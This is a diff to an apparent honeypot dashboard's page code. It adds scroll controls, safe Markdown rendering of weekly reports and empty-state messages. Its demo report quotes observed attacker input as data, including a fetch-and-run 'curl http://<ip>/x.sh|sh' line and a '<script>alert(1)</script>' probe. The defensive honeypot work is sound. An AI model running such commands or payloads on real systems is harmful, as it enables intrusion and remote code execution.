@@ -346,7 +346,7 @@ details.fold>.box,details.fold>.row{margin-top:10px}
     <div class="spg short" id="speciesGrid"></div><button type="button" class="showall"></button>
     <details class="fold sub-fold" data-fold="trophies"><summary>Trophy case <em>the best specimen of each species, kept for good</em></summary>
     <div class="troph" id="trophies"></div></details>
-    <p class="kind">Latest cards</p>
+    <div class="cardh"><p class="kind">Latest cards</p><button type="button" id="cardsL" aria-label="Previous cards">◀</button><button type="button" id="cardsR" aria-label="More cards">▶</button></div>
     <div class="cards" id="cards"></div>
   </div>
 </section>
@@ -410,7 +410,7 @@ details.fold>.box,details.fold>.row{margin-top:10px}
   <div class="box">
     <div class="sub"><h2>Weekly <em>reports</em></h2><span class="small">A summary of each week: what every trap caught and what attackers looked for. Contains attacker addresses, so only you see it.</span></div>
     <div class="tabs" id="repTabs"><span class="tabs" id="repList"></span><button type="button" id="repNow" aria-pressed="false">This week so far</button><button type="button" class="pri" id="repDl">Download .md</button></div>
-    <pre class="dterm" id="repView" style="max-height:480px;margin-top:12px" tabindex="0" aria-label="Weekly report"></pre>
+    <div class="rep" id="repView" tabindex="0" role="region" aria-label="Weekly report"></div>
   </div>
 </section>
 <section class="wrap">
@@ -484,6 +484,7 @@ details.fold>.box,details.fold>.row{margin-top:10px}
 .box.box>h2 [hidden]{display:none!important}
 
 .feed{height:300px;overflow:hidden;font-size:13px;display:flex;flex-direction:column;gap:3px}
+.feed:has(.empty){height:auto}.feed .empty{font-family:"Chakra Petch",sans-serif;margin:0}
 .feed div{flex:none;line-height:1.45;white-space:nowrap;overflow:hidden;text-overflow:ellipsis;animation:in .4s}
 @keyframes in{from{opacity:0;transform:translateX(-8px)}}
 .flink{flex:none;display:inline-flex;align-items:center;gap:8px;margin-left:12px;vertical-align:middle;font:600 12px/1 "JetBrains Mono",monospace;letter-spacing:.08em;text-transform:uppercase;color:var(--accent);text-decoration:none;text-shadow:none;padding:7px 10px 7px 12px;background:var(--tile);border:1px solid color-mix(in srgb,var(--accent) 35%,var(--line));transition:background .15s,border-color .15s,box-shadow .15s}
@@ -502,7 +503,12 @@ details.fold>.box,details.fold>.row{margin-top:10px}
 .sets .on{color:var(--green)}.sets .off{color:var(--dim)}
 .sets .help{font-size:13px;color:var(--dim);margin:6px 0 0}
 .sets .help a{color:var(--accent)}
-.sets input[type=checkbox]{width:18px;height:18px;accent-color:var(--accent)}
+.sets .st{font-size:13px}
+:is(.sets,.urlrow) input[type=checkbox]{appearance:none;-webkit-appearance:none;flex:none;display:grid;place-content:center;width:20px;height:20px;min-height:0;margin:0;padding:0;background:var(--well);border:1px solid var(--line-control);cursor:pointer}
+:is(.sets,.urlrow) input[type=checkbox]::before{content:"";width:12px;height:12px;background:var(--on-accent);clip-path:polygon(12% 46%,0 60%,38% 96%,100% 18%,86% 6%,37% 68%);scale:0}
+:is(.sets,.urlrow) input[type=checkbox]:checked{background:var(--accent);border-color:var(--accent)}:is(.sets,.urlrow) input[type=checkbox]:checked::before{scale:1}
+:is(.sets,.urlrow) input[type=checkbox]:hover:enabled{border-color:var(--accent)}:is(.sets,.urlrow) input[type=checkbox]:disabled{opacity:.45;cursor:not-allowed}
+@media(forced-colors:active){:is(.sets,.urlrow) input[type=checkbox]{appearance:auto;-webkit-appearance:auto}}
 .logbar{display:flex;flex-wrap:wrap;gap:8px;margin:12px 0}
 .logbar input,.logbar select{font:13px "JetBrains Mono",monospace;background:var(--well);color:var(--ink);border:1px solid var(--line-control);padding:8px 10px;min-height:var(--control-md)}
 .logbar input{flex:1 1 260px}
@@ -596,6 +602,13 @@ details.fold>.box,details.fold>.row{margin-top:10px}
 .card .pw{color:var(--yellow)}
 .empty{font-size:14px;color:var(--dim);padding:8px 0}
 .empty::before{content:"[ NO SIGNAL ] ";font:12px "JetBrains Mono",monospace;color:var(--dim)}
+.cards.r{mask-image:linear-gradient(90deg,#000 calc(100% - 64px),#0000)}.cards.l{mask-image:linear-gradient(270deg,#000 calc(100% - 64px),#0000)}.cards.l.r{mask-image:linear-gradient(90deg,#0000,#000 64px calc(100% - 64px),#0000)}
+.cardh{display:flex;align-items:center;gap:8px;margin-bottom:8px}.cardh .kind{margin:0 auto 0 0}.cardh button{width:var(--control-md);padding:0}
+.rep{max-height:560px;overflow:auto;margin-top:12px;padding:4px 16px 16px;background:var(--well);border:1px solid var(--line);font-size:15px;color:var(--dim)}
+.rep h3{margin:12px 0 4px;font-size:20px;color:var(--ink)}.rep h4{margin:24px 0 8px;font-size:17px;color:var(--accent)}.rep p{margin:0 0 8px;max-width:75ch}.rep ul{margin:0 0 8px;padding-left:20px}.rep li{overflow-wrap:anywhere}
+.rep .tw{overflow-x:auto;margin-bottom:12px;background:linear-gradient(90deg,var(--well) 40%,#0000) 0 0/40px 100% no-repeat local,linear-gradient(270deg,var(--well) 40%,#0000) 100% 0/40px 100% no-repeat local,linear-gradient(90deg,color-mix(in srgb,var(--accent) 35%,#0000),#0000) 0 0/16px 100% no-repeat scroll,linear-gradient(270deg,color-mix(in srgb,var(--accent) 35%,#0000),#0000) 100% 0/16px 100% no-repeat scroll}.rep table{border-collapse:collapse;width:100%}.rep th{font-size:13px;font-weight:600;color:var(--dim);white-space:nowrap}.rep td{color:var(--ink)}
+.rep :is(th,td){padding:6px 14px 6px 0;text-align:left;vertical-align:top;border-bottom:1px solid var(--line)}.rep .n{text-align:right;white-space:nowrap;font-variant-numeric:tabular-nums}.rep :is(th,td):last-child{padding-right:0}
+.rep code{font:13px/20px "JetBrains Mono",monospace;color:var(--code);overflow-wrap:anywhere}.rep td:first-child{min-width:130px}@media(max-width:700px){.rep{padding:4px 12px 12px;font-size:14px}.rep :is(th,td){padding-right:8px}.rep th{white-space:normal}.rep td:first-child{min-width:84px}}.rep td b{margin-left:4px;padding:0 6px;font-size:13px;color:var(--on-accent);background:var(--yellow)}
 .troph{display:grid;grid-template-columns:repeat(auto-fill,minmax(min(100%,270px),1fr));gap:12px;margin-bottom:18px}
 .troph .card{flex:none}
 .card .won{font-size:13px;color:var(--dim)}
@@ -624,7 +637,7 @@ details.fold>.box,details.fold>.row{margin-top:10px}
 .fam .tr code{display:block;font:12px "JetBrains Mono",monospace;color:var(--code);white-space:nowrap;overflow:hidden;text-overflow:ellipsis}
 .fam .tr span:last-child{color:var(--dim);font:12px "JetBrains Mono",monospace}
 .tchips{display:flex;flex-wrap:wrap;gap:var(--space-8)}
-.urlrow{display:flex;gap:10px;align-items:flex-start;padding:8px 0;border-top:1px solid var(--line);cursor:pointer}.urlrow input{width:18px;height:18px;min-height:0;margin:2px 0 0;flex:none;accent-color:var(--accent)}.urlrow>span{min-width:0}.urlrow code{display:block;overflow-wrap:anywhere;margin-bottom:4px}.urlrow small{display:block;margin-top:4px;font-size:13px;color:var(--dim)}
+.urlrow{display:flex;gap:10px;align-items:flex-start;padding:8px 0;border-top:1px solid var(--line);cursor:pointer}.urlrow input{translate:0 1px}.urlrow>span{min-width:0}.urlrow code{display:block;overflow-wrap:anywhere;margin-bottom:4px}.urlrow small{display:block;margin-top:4px;font-size:13px;color:var(--dim)}
 .tchip{font:12px "JetBrains Mono",monospace;--r:initial;padding:2px 8px;border:1px solid var(--r,var(--line-control));color:var(--ink);background:var(--panel);margin:0;min-height:0;clip-path:none}
 button.tchip{cursor:pointer}
 button.tchip:hover,button.tchip:focus-visible{background:var(--track)}
@@ -830,7 +843,7 @@ option{background:var(--tile);color:var(--ink)}
   .dos{position:static;padding:0;overflow:visible}.dos::before{display:none}.dosIn{max-height:none;overflow:visible}
   .dosIn{box-shadow:none;border:1px solid #000;background:#fff;color:#000}
   .dosIn *{color:#000!important;background:#fff!important;border-color:#999!important;max-height:none!important}
-  .dosIn .x,.dacts,.more{display:none!important}
+  .dosIn .x,.dacts,.more,.noprint{display:none!important}
   .oRest[hidden]{display:inline!important}
 }
 </style>
@@ -1199,7 +1212,7 @@ const initReveal=()=>{
   addEventListener('scroll',()=>{if(pend)return;pend=true;requestAnimationFrame(()=>{pend=false;
     document.querySelectorAll('.rv:not(.in)').forEach(el=>{const r=el.getBoundingClientRect();if(r.height&&r.bottom<0){offSeen(el);el.classList.add('in')}})})},{passive:true});
 };
-const CALM={now:'no bots in the tarpit right now',time:'no time wasted yet',bans:'no bans yet',ai:'nobody in the fake shell yet',community:'no community reports yet'};
+const CALM={now:'nobody right now',time:'none yet',bans:'none yet',ai:'nobody yet',community:'none yet'}; /* short: they sit inside a ring */
 /* ---------- rings round the headline numbers: progress to the next milestone ---------- */
 const RT=48;
 document.querySelectorAll('.k .ring svg').forEach(sv=>{
@@ -1236,9 +1249,9 @@ const draw=()=>{
   countTo($('kComm'),S.community,itr,CALM.community);ringSet('kComm',+S.community||0,itr);
   countTo($('pBan'),S.bans,itr);countTo($('pAi'),S.ai,itr);countTo($('pTime'),S.seconds,hrs);
   const tot=S.stages[0]||1;
-  $('stages').innerHTML=ST.map((s,i)=>`<div class="stage"><header><span>${i+1}. ${s[0]}</span><span class="mono">${it(S.stages[i])}</span></header><div class="bar" style="--c:${s[2]}"><i style="width:${Math.min(100,Math.max(2,S.stages[i]/tot*100))}%"></i></div><p>${s[1]}</p></div>`).join('');
+  $('stages').innerHTML=ST.map((s,i)=>`<div class="stage"><header><span>${i+1}. ${s[0]}</span><span class="mono">${it(S.stages[i])}</span></header><div class="bar" style="--c:${s[2]}"><i style="width:${S.stages[i]?Math.min(100,Math.max(2,S.stages[i]/tot*100)):0}%"></i></div><p>${s[1]}</p></div>`).join('');
   const top=Object.values(S.countries).sort((a,b)=>b.n-a.n).slice(0,7),mx=top[0]?top[0].n:1;
-  $('ctry').innerHTML=top.map(c=>`<div><span>${esc(c.name)}</span><div class="bar" style="--c:var(--accent);margin:0"><i style="width:${c.n/mx*100}%"></i></div><span class="mono">${it(c.n)}</span></div>`).join('');
+  $('ctry').innerHTML=top.map(c=>`<div><span>${esc(c.name)}</span><div class="bar" style="--c:var(--accent);margin:0"><i style="width:${c.n/mx*100}%"></i></div><span class="mono">${it(c.n)}</span></div>`).join('')||'<p class="empty">No countries yet: they show up with the first attack.</p>';
 };
 const feed=$('feed');
 // evLabel: kinded events are our own actions (reports, unbans, errors), labeled
@@ -1251,7 +1264,7 @@ const line=e=>{
   const t=e.t?new Date(e.t):new Date();
   if(!PUBLIC&&e.ip)d.dataset.ip=e.ip;
   d.innerHTML=`<span class="t">${t.toLocaleTimeString('en-GB')}</span> <span class="${cls}">[${lab}]</span> <span class="ip">${esc(e.ip)}</span> ${esc(e.country)} · ${esc(e.msg)}`;
-  feed.prepend(d);while(feed.children.length>40)feed.lastChild.remove();
+  feed.querySelector('.empty')?.remove();feed.prepend(d);while(feed.children.length>40)feed.lastChild.remove();
 };
 // the globe is never dead: with nothing new for a while it replays, faintly, an arc
 // from the last hour
@@ -1299,14 +1312,16 @@ const play=async()=>{
     for(const [i,c] of replay.entries()){
       const p=outParts(c.out);
       for(const [k,t,sp] of [['p',promptOf(c.host),0],['c',c.cmd+'\n',60],['o',p.head,6]]){
+        if(my!==gen)return; // another replay took the screen
         const s=document.createElement('span');s.className=k;term.append(s);
         if(!sp)s.textContent=t;else for(const ch of t){if(my!==gen)return;s.textContent+=ch;if(ch==='\n')toEnd();await wait(sp)}
         toEnd();
       }
+      if(my!==gen)return;
       if(p.rest){const w=document.createElement('span');w.className='o';
         if(EXPAND.has('r:'+i))outFill(w,p.rest,c.trunc);else outRest(w,'r:'+i,p.rest,c.trunc,p.nl);
         term.append(w);toEnd()}
-      if(c.ice){await wait(350);const s=span('ice','');term.append(s);
+      if(c.ice){await wait(350);if(my!==gen)return;const s=span('ice','');term.append(s);
         for(const ch of iceText(c)){if(my!==gen)return;s.textContent+=ch;await wait(18)}toEnd()}
       await wait(500);
     }
@@ -1588,21 +1603,28 @@ const drawBestiary=()=>{
     +(miss?`<div class="slot"><div><b>+${miss}</b>more trophies<br>to win</div></div>`:'');
   $('cards').innerHTML=B.cards.length?B.cards.map(c=>cardHTML(c)).join('')
     :'<p class="empty">No interesting attackers yet: give the traps a few hours.</p>';
+  cardsAt();
 };
+// the row of cards fades on the side where it goes on; the arrows move it by a screenful
+const cardsAt=()=>{const c=$('cards'),end=c.scrollWidth-c.clientWidth,l=c.scrollLeft>4,r=c.scrollLeft<end-4;
+  c.classList.toggle('l',l);c.classList.toggle('r',r);$('cardsL').disabled=!l;$('cardsR').disabled=!r;$('cardsL').hidden=$('cardsR').hidden=end<5};
+const cardsGo=d=>$('cards').scrollBy({left:d*Math.max(302,$('cards').clientWidth-120),behavior:STILL?'auto':'smooth'});
+$('cardsL').onclick=()=>cardsGo(-1);$('cardsR').onclick=()=>cardsGo(1);
+$('cards').addEventListener('scroll',cardsAt,{passive:true});new ResizeObserver(cardsAt).observe($('cards'));
 const drawWall=()=>{
   if(!WALLS)return;$('wallBox').hidden=false;
   const w=WALLS[wallTab];
   $('wNow').setAttribute('aria-pressed',wallTab==='current');$('wLast').setAttribute('aria-pressed',wallTab==='last');
   $('wLast').hidden=!WALLS.last;
   if(!w){$('wallWeek').textContent='';$('wall').innerHTML='<p class="empty">Nothing yet.</p>';return}
-  $('wallWeek').textContent=`Week ${w.week} · ${it(w.totalPasswords)} different passwords, ${it(w.totalCommands)} different commands`;
+  $('wallWeek').textContent=`Week ${w.week} · ${it(w.totalPasswords)}${w.morePasswords?' or more':''} different passwords, ${it(w.totalCommands)}${w.moreCommands?' or more':''} different commands`;
   const mx=Math.max(1,...w.passwords.map(x=>x.n));
   $('wall').innerHTML=`
     <div class="w"><h3>Most tried passwords</h3>${w.passwords.length?w.passwords.map(x=>`<div class="pwr"><div>${esc(x.k)||'(empty)'}<div class="bar" style="--c:var(--red)"><i style="width:${x.n/mx*100}%"></i></div></div><span>${it(x.n)}</span></div>`).join(''):'<p class="empty">No logins yet.</p>'}</div>
     <div class="w"><h3>Most patient bot</h3>${w.patient?`<div class="big">${dur(w.patient.sec)}</div><p style="margin:6px 0 0">${esc(w.patient.name)}</p><p class="small" style="margin:2px 0 0">${esc(w.patient.country||'Unknown')} · <span class="mono">${esc(w.patient.ip)}</span></p>`:'<p class="empty">No one yet.</p>'}
-      <h3 style="margin-top:18px">Species of the week</h3>${w.species.map((x,i)=>`<div class="pwr" style="font-family:inherit"><span>${i+1}. ${esc(x.k)}</span><span>${it(x.n)}</span></div>`).join('')||'<p class="empty">–</p>'}</div>
+      <h3 style="margin-top:18px">Species of the week</h3>${w.species.map((x,i)=>`<div class="pwr" style="font-family:inherit"><span>${i+1}. ${esc(x.k)}</span><span>${it(x.n)}</span></div>`).join('')||'<p class="empty">No species yet.</p>'}</div>
     <div class="w"><h3>Most creative command</h3>${w.creative?`<div class="quote">$ ${esc(w.creative)}</div>`:'<p class="empty">Nothing creative yet.</p>'}
-      <h3 style="margin-top:18px">Most typed commands</h3>${w.commands.map(x=>`<div class="pwr"><span style="overflow:hidden;text-overflow:ellipsis;white-space:nowrap">$ ${esc(x.k)}</span><span>${it(x.n)}</span></div>`).join('')||'<p class="empty">–</p>'}</div>
+      <h3 style="margin-top:18px">Most typed commands</h3>${w.commands.map(x=>`<div class="pwr"><span style="overflow:hidden;text-overflow:ellipsis;white-space:nowrap">$ ${esc(x.k)}</span><span>${it(x.n)}</span></div>`).join('')||'<p class="empty">No commands yet.</p>'}</div>
     <div class="w" style="grid-column:1/-1"><h3>Ransom notes collected</h3>${(w.ransoms||[]).length?w.ransoms.map(n=>`<div class="quote" style="margin-bottom:10px;color:var(--amber);border-color:var(--amber)">${esc(n.note)}<div class="small" style="margin-top:6px;font-family:'Chakra Petch',sans-serif">left in ${esc(n.where)} · ${esc(n.country||'Unknown')} · ${ago(n.t)}</div></div>`).join(''):'<p class="empty">No ransom notes yet: the fake databases are waiting.</p>'}
       <h3 style="margin-top:14px">Prompts sent to the stolen GPU</h3>${(w.prompts||[]).length?w.prompts.map(x=>`<div class="pwr"><span style="overflow:hidden;text-overflow:ellipsis;white-space:nowrap">&gt; ${esc(x.k)}</span><span>×${it(x.n)}</span></div>`).join(''):'<p class="empty">No GPU thieves yet.</p>'}
       <h3 style="margin-top:14px">Wallets they tried to drain the fake funds into</h3>${(w.heists||[]).length?w.heists.map(x=>`<div class="pwr"><span style="overflow:hidden;text-overflow:ellipsis;white-space:nowrap">${esc(x.k)}</span><span>×${it(x.n)}</span></div>`).join(''):'<p class="empty">No heists yet.</p>'}</div>`;
@@ -1866,31 +1888,53 @@ demo · dev · 2026-12-07 – 2026-12-14
 
 | Decoy | Hits | IPs | Depth | Bans | Time held | Change |
 |---|---:|---:|---:|---:|---:|---:|
-| tarpit | 1840 | 540 | 3.4 | 0 | 31h 12m | +14% |
-| wp | 960 | 88 | 10.9 | 41 | 0s | +6% |
+| \`tarpit\` | 1840 | 540 | 3.4 | 0 | 31h 12m | +14% |
+| \`wp\` | 960 | 88 | 10.9 | 41 | 0s | +6% |
 
-Silent this week: vector
+Silent this week: \`vector\`
 
 ## AI shell
 
 | Command | Sessions |
 |---|---:|
-| cat /proc/cpuinfo | 31 |
-| curl http://<ip>/x.sh\\|sh | 12 |
+| \`cat /proc/cpuinfo\` | 31 |
+| \`curl http://<ip>/x.sh\\|sh\` | 12 |
 
 ## Looked for, not found
 
 | Path | Requests |
 |---|---:|
-| /.git/HEAD **new** | 77 |
-| /<script>alert(1)<\/script> | 3 |
+| \`/.git/HEAD\` **new** | 77 |
+| \`/<script>alert(1)<\/script>\` | 3 |
 
 ## New this week
 
-- path: /.git/HEAD (77)
+- path: \`/.git/HEAD\` (77)
 `;
 let REPS=[],repCur=null;
-const repShow=(id,text)=>{repCur={id,text};$('repView').textContent=text;
+// The Markdown report as elements. It quotes what attackers typed, so everything goes in as text:
+// no HTML, no links. Only the forms report.go writes: titles, tables, lists, paragraphs.
+const mdView=text=>{
+  const out=document.createDocumentFragment(),el=(tag,to,cls)=>{const e=document.createElement(tag);if(cls)e.className=cls;to.append(e);return e};
+  const inline=(to,t)=>{for(const m of t.matchAll(/`([^`]*)`|\*\*(.+?)\*\*|\*([^*]+)\*|[^`*]+|[`*]/g)){
+    if(m[1]!==undefined)el('code',to).textContent=m[1];else if(m[2])el('b',to).textContent=m[2];else if(m[3])el('i',to).textContent=m[3];else to.append(m[0])}};
+  const cells=l=>l.replace(/^\|/,'').replace(/\|\s*$/,'').split(/(?<!\\)\|/).map(c=>c.trim().replaceAll('\\|','|'));
+  const lines=text.split('\n');
+  for(let i=0;i<lines.length;i++){
+    const l=lines[i],h=l.match(/^(##?) (.*)/);
+    if(!l.trim())continue;
+    if(h)inline(el(h[1]==='#'?'h3':'h4',out),h[2]);
+    else if(l[0]==='|'&&/^\|[-:| ]+$/.test(lines[i+1]||'')){
+      const num=cells(lines[i+1]).map(c=>c.endsWith(':')),t=el('table',el('div',out,'tw'));
+      const row=(to,tag,cs)=>{const r=el('tr',to);cs.forEach((c,k)=>inline(el(tag,r,num[k]?'n':''),c))};
+      row(el('thead',t),'th',cells(l));const body=el('tbody',t);
+      for(i++;(lines[i+1]||'')[0]==='|';)row(body,'td',cells(lines[++i]));
+    }else if(l.startsWith('- ')){const u=el('ul',out);inline(el('li',u),l.slice(2));while((lines[i+1]||'').startsWith('- '))inline(el('li',u),lines[++i].slice(2))}
+    else inline(el('p',out),l);
+  }
+  return out;
+};
+const repShow=(id,text)=>{repCur={id,text};$('repView').replaceChildren(mdView(text));$('repView').scrollTop=0;
   for(const b of $('repTabs').querySelectorAll('button[data-id],#repNow'))b.setAttribute('aria-pressed',String((b.dataset.id||'now')===id))};
 const repFetch=async(id,url,opt)=>{
   if(!LIVE){repShow(id,DEMO_REPORT);return}
@@ -1983,6 +2027,7 @@ const demoDossier=ip=>{
   return {...base,speciesId:sid,traps:base.tarpitSec?3:0,timeline:tl.reverse(),commands:base.sample||[],hosts:(base.sample||[]).some(x=>/\[link\]/.test(x))?['[link]']:[],images:[],tags:[base.species],
     keys:/authorized_keys/.test(base.sample||[])?['ssh-ed25519 SHA256:Demo7FakeKeyFingerprintDoNotUse']:[],
     thread:sid==='secrets'?{took:[{at:t0/1e3|0,what:'/.env'}],back:[{at:(t0/1e3|0)+259200,took:t0/1e3|0,ip:'198.51.100.23',from:'',what:'/.env',door:'mail (SMTP)',user:'billing',in:true,n:3}],used:[]}:null,
+    letin:sid==='miner'?{in:[{at:t0/1e3|0,user:'deploy',pw:'Harbor-Lamp-7',how:'tries',door:'SSH',n:2,cmds:0}],back:[{at:(t0/1e3|0)+93600,before:t0/1e3|0,ip:'198.51.100.23',user:'deploy',pw:'Harbor-Lamp-7',in:true}],used:[],common:[]}:null,
     fwAllowed:sid==='hijacker'?['203.0.113.60','198.51.100.23']:[],
     setpw:/passwd|chpasswd/.test(base.sample||[])?['root=koJ9…','superset=Tr9x…']:[],markers:/echo/.test(base.sample||[])?['__RP_A__','___GSCAN_END___']:[],payloads:(base.sample||[]).some(x=>/wget|curl/.test(x))?['/tmp/amd64','.i1']:[],
     samples:(base.sample||[]).some(x=>/wget|curl/.test(x))?[{path:'/var/.c/.s/.u',size:5120,sha256:'9f2c4e1ad0b7c3e85a61f04d2b9e7c13a58d06f4e2b1c9a7d3e5f08b6c4a2d91'}]:[],
@@ -2020,6 +2065,12 @@ const thrDos=c=>!c?'':`<h4 style="margin-top:10px">Bait passwords</h4><p class="
   ...(c.took||[]).map(x=>[x.at,`Found a password in ${esc(x.what)}${x.from?`, on the fake machine of ${thrIp(x.from)}`:''}`]),
   ...(c.back||[]).map(x=>[x.at,x.same?`Tried that password (${esc(x.what)}) on ${thrDoor(x)}`:`Its password (${esc(x.what)}) came back${x.took?`, ${thrAgo(x.at-x.took)} later,`:''} from ${thrIp(x.ip)}, on ${thrDoor(x)}`]),
   ...(c.used||[]).map(x=>[x.at,`Used a password given to ${thrIp(x.from)} (${esc(x.what)}) on ${thrDoor(x)}`])].sort((a,b)=>a[0]-b[0]).map(([t,x])=>`<li><time>${canT(t)}</time><span>${x}</span></li>`).join('')}</ul>${[...(c.back||[]),...(c.used||[])].some(x=>!x.same)?'<p class="dhelp">Two addresses sharing a password is a clue, not proof that they are the same person: stolen passwords get sold.</p>':''}`;
+const letPair=x=>`<span class="mono">${esc(x.user)} / ${esc(x.pw)}</span>`;
+const letHow={list:'a password it always accepts',tries:'after several attempts, its own or of others with this password',set:'a password that a visitor had set on the fake machine'};
+const letDos=c=>!c?'':`<h4 style="margin-top:10px">Let into the fake shell</h4><p class="dhelp">The fake shell is not a real machine: nothing was at risk, and you have nothing to do.</p><ul class="dtl dcan dlet">${[
+  ...(c.in||[]).map(x=>[x.at,`Let in${x.n>1?` ${it(x.n)} times`:''} on ${esc(x.door)} with ${letPair(x)}${letHow[x.how]?`, ${letHow[x.how]}`:''}. ${x.cmds?`It typed ${it(x.cmds)} command${x.cmds>1?'s':''}.`:'It typed nothing.'}`]),
+  ...(c.used||[]).map(x=>[x.at,`Tried ${letPair(x)}, which had let in ${thrIp(x.ip)} ${thrAgo(x.at-x.before)} earlier. ${x.in?'It got in too.':'It did not get in.'}`]),
+  ...(c.back||[]).map(x=>[x.at,`${thrIp(x.ip)} tried the same user and password (${letPair(x)}) ${thrAgo(x.at-x.before)} later. ${x.in?'It got in too.':'It did not get in.'}`])].sort((a,b)=>a[0]-b[0]).map(([t,x])=>`<li><time>${canT(t)}</time><span>${x}</span></li>`).join('')}</ul>${(c.common||[]).map(x=>`<p class="dhelp">${it(x.n)}${x.more?' or more':''} other addresses tried ${letPair(x)} too: a common pair, which says nothing about who they are.</p>`).join('')}${(c.back||[]).length+(c.used||[]).length?'<p class="dhelp">The same user and password from two addresses is a clue, not proof that they are the same person: many bots try the same lists.</p>':''}`;
 const drawDossier=d=>{
   const r=RC[d.rarity]||'var(--accent)',sp=SPRITE[d.speciesId];
   const el=$('dosIn');el.style.setProperty('--r',r);
@@ -2043,7 +2094,8 @@ const drawDossier=d=>{
       ${(d.downloaders||[]).length?`<h4 style="margin-top:10px">Renamed downloaders</h4><div class="tchips">${d.downloaders.map(k=>`<span class="tchip">${esc(k)}</span>`).join('')}</div>`:''}
       ${(d.setpw||[]).length?`<h4 style="margin-top:10px">Passwords it set</h4><div class="tchips">${d.setpw.map(k=>`<span class="tchip">${esc(k)}</span>`).join('')}</div>`:''}
       ${canDos(d.canary)}
-      ${thrDos(d.thread)}
+      <div class="noprint">${letDos(d.letin)}</div>
+      <div class="noprint">${thrDos(d.thread)}</div>
       ${(d.markers||[]).length?`<h4 style="margin-top:10px">Script markers</h4><div class="tchips">${d.markers.map(k=>`<span class="tchip">${esc(k)}</span>`).join('')}</div>`:''}
       ${(d.payloads||[]).length?`<h4 style="margin-top:10px">Files dropped or run</h4><div class="tchips">${d.payloads.map(f=>`<span class="tchip">${esc(f)}</span>`).join('')}</div>`:''}
       ${(d.samples||[]).length?`<h4 style="margin-top:10px">Payloads it wrote, kept as samples</h4><div class="tchips">${d.samples.map(x=>`<span class="tchip" title="SHA-256 ${esc(x.sha256)}">${esc(x.path)} · ${x.size>=1024?(x.size/1024).toFixed(1)+' KB':x.size+' B'} · ${esc(x.sha256.slice(0,12))}…</span>`).join('')}</div>`:''}
@@ -2452,6 +2504,7 @@ const live=st=>{
   stat(`LIVE · ${name}`,true);
   $('note').textContent='';
   [...(S.feed||[])].reverse().forEach(line);
+  if(!feed.children.length)feed.innerHTML='<p class="empty">No events yet: give the traps a few hours. New ones appear here by themselves.</p>';
   for(const e of [...(S.feed||[])].reverse())if(!e.kind&&e.lat!=null&&e.lon!=null&&e.t&&Date.now()-Date.parse(e.t)<36e5){RECENT.push([Date.parse(e.t),e.lat,e.lon,e.stage]);if(RECENT.length>300)RECENT.shift()}
   if(S.feed&&S.feed[0])$('last').textContent=S.feed[0].country;
   draw();
